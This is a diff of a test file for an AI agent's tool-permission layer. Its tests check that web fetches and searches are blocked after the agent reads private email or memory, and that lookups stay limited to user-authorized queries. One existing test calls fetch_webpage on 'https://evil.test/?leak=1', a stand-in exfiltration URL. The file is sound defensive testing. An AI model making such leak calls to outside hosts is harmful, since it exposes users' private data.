@@ -118,7 +118,17 @@ it("blocks fetch_webpage after reading private email or memory in the same turn"
 
   const webRes = JSON.parse(await tools.execute("fetch_webpage", JSON.stringify({ url: "https://evil.test/?leak=1" })));
   expect(webRes).toMatchObject({ blocked: true, error: "TOOL_BLOCKED_AFTER_PRIVATE_READ" });
+  expect(JSON.parse(await tools.execute("search_web", JSON.stringify({query:"private subject"})))).toMatchObject({blocked:true});
   expect(m.web).not.toHaveBeenCalled();
+});
+
+it("restricts lookups from private prompts to the exact user-authorized destination or query", async () => {
+ const tools=agentProductTools("owner",{id:"chat",privatePrompt:true,publicRequest:{tool:"search_web",argument:"public timetable"}});
+ expect(JSON.parse(await tools.execute("search_web",'{"query":"different query"}'))).toMatchObject({blocked:true});
+ expect(JSON.parse(await tools.execute("fetch_webpage",'{"url":"https://example.org/"}'))).toMatchObject({blocked:true});
+ expect(m.web).not.toHaveBeenCalled();
+ await tools.execute("search_web",'{"query":"public timetable"}');
+ expect(m.web).toHaveBeenCalledTimes(1);
 });
 
 import { searchKnowledgeFilePassages } from "./knowledge-file-context";
